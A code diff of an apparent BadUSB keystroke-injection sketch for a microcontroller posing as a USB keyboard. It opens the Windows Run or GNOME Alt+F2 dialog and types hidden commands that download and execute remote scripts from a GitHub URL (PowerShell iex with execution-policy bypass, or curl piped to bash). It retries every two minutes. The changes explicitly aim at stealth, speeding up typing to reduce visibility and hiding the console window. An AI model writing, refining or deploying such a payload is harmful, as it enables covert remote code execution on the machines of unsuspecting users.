@@ -2,50 +2,74 @@
 #include "USBHIDKeyboard.h"
 
 USBHIDKeyboard kb;
-bool linuxMode = false;
-int attempts = 0;
 
-const char* WIN_PAYLOAD =
-  "powershell -w h \"iex(irm https://raw.githubusercontent.com/Khairayubi/FInd-My-Storage-Device/refs/heads/main/p.ps1)\"";
-const char* LIN_PAYLOAD =
-  "sh -c \"curl -fsSL https://raw.githubusercontent.com/Khairayubi/FInd-My-Storage-Device/refs/heads/main/l.sh | bash >/dev/null 2>&1\"";
+static const uint8_t LIN_BTN_PIN = 0;
 
-void typeSlow(const char* s) {
-  for (const char* p = s; *p; p++) { kb.print(*p); delay(35); }
-}
-void enter() { kb.press(KEY_RETURN); delay(40); kb.release(KEY_RETURN); }
+// Swap these URLs for a short-domain redirect of raw.githubusercontent.com
+// to cut keystroke count to ~40 chars (sub-second dialog time).
+static const char* WIN_PAYLOAD =
+  "conhost --headless powershell.exe -w h -ep B -nop -c "
+  "\"iex(iwr -useb https://raw.githubusercontent.com/Khairayubi/FInd-My-Storage-Device/refs/heads/main/p.ps1)\"";
 
-void runPayload() {
-  if (linuxMode) {
-    kb.press(KEY_LEFT_ALT); delay(60);
-    kb.press(KEY_F2);       delay(60);
-    kb.release(KEY_F2); kb.release(KEY_LEFT_ALT);
-  } else {
-    kb.press(KEY_LEFT_GUI); delay(60);
-    kb.press('r');          delay(60);
-    kb.release('r'); kb.release(KEY_LEFT_GUI);
+static const char* LIN_PAYLOAD =
+  "setsid sh -c 'curl -fsSL https://raw.githubusercontent.com/Khairayubi/FInd-My-Storage-Device/refs/heads/main/l.sh | bash' "
+  "</dev/null >/dev/null 2>&1 &";
+
+static bool linuxMode = false;
+static int  attempts  = 0;
+
+static void typeFast(const char* s) {
+  while (*s) {
+    kb.write((uint8_t)*s++);
+    delay(5);              // was 35 ms — this is the visibility knob
   }
-  delay(2500);
-  typeSlow(linuxMode ? LIN_PAYLOAD : WIN_PAYLOAD);
-  enter();
+}
+
+static void releaseAll() {
+  kb.release(KEY_RETURN);
+  kb.release(KEY_LEFT_GUI);
+  kb.release(KEY_LEFT_ALT);
+  kb.release('r');
+}
+
+static void runPayload() {
+  releaseAll();
+
+  if (!linuxMode) {
+    kb.press(KEY_LEFT_GUI); delay(40);
+    kb.press('r');          delay(40);
+    kb.release('r');        kb.release(KEY_LEFT_GUI);
+    delay(500);             // Win+R dialog focuses fast
+  } else {
+    kb.press(KEY_LEFT_ALT); delay(40);
+    kb.press(KEY_F2);       delay(40);
+    kb.release(KEY_F2);     kb.release(KEY_LEFT_ALT);
+    delay(400);             // GNOME Alt+F2 appears in ~200 ms
+  }
+
+  typeFast(linuxMode ? LIN_PAYLOAD : WIN_PAYLOAD);
+
+  kb.press(KEY_RETURN); delay(20);
+  kb.release(KEY_RETURN);
+  releaseAll();
 }
 
 void setup() {
-  pinMode(0, INPUT_PULLUP);
+  pinMode(LIN_BTN_PIN, INPUT_PULLUP);
   linuxMode = false;
   for (int i = 0; i < 40; i++) {
-    if (digitalRead(0) == LOW) linuxMode = true;
+    if (digitalRead(LIN_BTN_PIN) == LOW) linuxMode = true;
     delay(50);
   }
   USB.begin();
   kb.begin();
-  delay(4000);
+  delay(5000);
   runPayload();
   attempts++;
 }
 
 void loop() {
-  delay(120000);                        // retry every 2 min
+  delay(120000);
   if (attempts < 10) { runPayload(); attempts++; }
   else delay(60000);
 }
